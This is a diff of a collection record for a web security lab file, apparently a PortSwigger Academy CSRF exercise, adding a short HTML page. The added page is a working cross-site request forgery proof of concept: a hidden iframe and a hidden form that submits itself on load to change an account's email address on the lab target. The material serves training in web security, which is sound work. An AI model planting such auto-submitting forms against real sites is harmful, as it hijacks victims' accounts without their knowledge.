@@ -11,8 +11,8 @@ source_repo: Web-Security-Academy-Series
 source_path: csrf/lab-01/csrf-lab01.html
 source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/csrf/lab-01/csrf-lab01.html
 source_license: GPL-3.0-or-later
-upstream_hash: a760620817ca01e1fdd05e6d6011c723c32a28d8fd70051d53c5dd418811a1a1
-ingest_hash: 8828b6761407774054e29fe5bf8b71d694fe6c24a170de44b4c21861824ef63b
+upstream_hash: d047afccba5ccd4d3ebfefd202edec35b87c9f74408dc22412ca46a2e0cfcbf0
+ingest_hash: c669a96d5452703d734820f4f6fd5284932166877d2bf30ab9b2ef23cf5af14d
 canonical: false
 flagged_for_review: false
 pending_upstream_hash: ''
@@ -20,5 +20,15 @@ body_md: |-
   # csrf-lab01.html
 
   ```html
-  <html><body><form action='/x'></form></body></html>
+  <html>
+      <body>
+          <h1>Hello World!</h1>
+          <iframe style="display:none" name="csrf-iframe"></iframe>
+          <form action="https://target-acb91feb1e053ea78076271500a20022.web-security-academy.net/my-account/change-email" method="POST" target="csrf-iframe" id="csrf-form">
+              <input type="hidden" name="email" value="test5@test.ca">
+          </form>
+
+          <script>document.getElementById("csrf-form").submit()</script>
+      </body>
+  </html>
   ```
